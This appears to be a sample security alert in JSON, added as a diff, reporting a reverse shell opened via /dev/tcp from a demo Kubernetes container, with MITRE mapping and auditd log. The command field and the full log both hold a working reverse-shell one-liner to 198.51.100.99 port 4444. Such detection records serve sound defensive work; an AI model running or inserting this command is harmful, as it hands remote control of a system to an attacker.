@@ -1,0 +1,35 @@
+{
+  "id": "1796990200.20899",
+  "timestamp": "2026-12-11T19:01:40.000+0000",
+  "rule": {
+    "id": "100140",
+    "level": 14,
+    "description": "Interactive reverse shell spawned inside container via /dev/tcp",
+    "groups": ["syscheck", "attack", "container"],
+    "mitre": {
+      "id": ["T1059.004"],
+      "tactic": ["Execution"],
+      "technique": ["Unix Shell"]
+    }
+  },
+  "agent": {
+    "id": "014",
+    "name": "checkout-api",
+    "ip": "10.244.1.15"
+  },
+  "decoder": {
+    "name": "auditd"
+  },
+  "data": {
+    "srcip": "10.244.1.15",
+    "dstip": "198.51.100.99",
+    "dstport": "4444",
+    "command": "/bin/sh -i >& /dev/tcp/198.51.100.99/4444 0>&1",
+    "kubernetes": {
+      "namespace_name": "demo-workload",
+      "pod_name": "checkout-api",
+      "container_name": "api"
+    }
+  },
+  "full_log": "type=EXECVE msg=audit(1796990200.123:901): argc=3 a0=\"/bin/sh\" a1=\"-c\" a2=\"/bin/sh -i >& /dev/tcp/198.51.100.99/4444 0>&1\""
+}
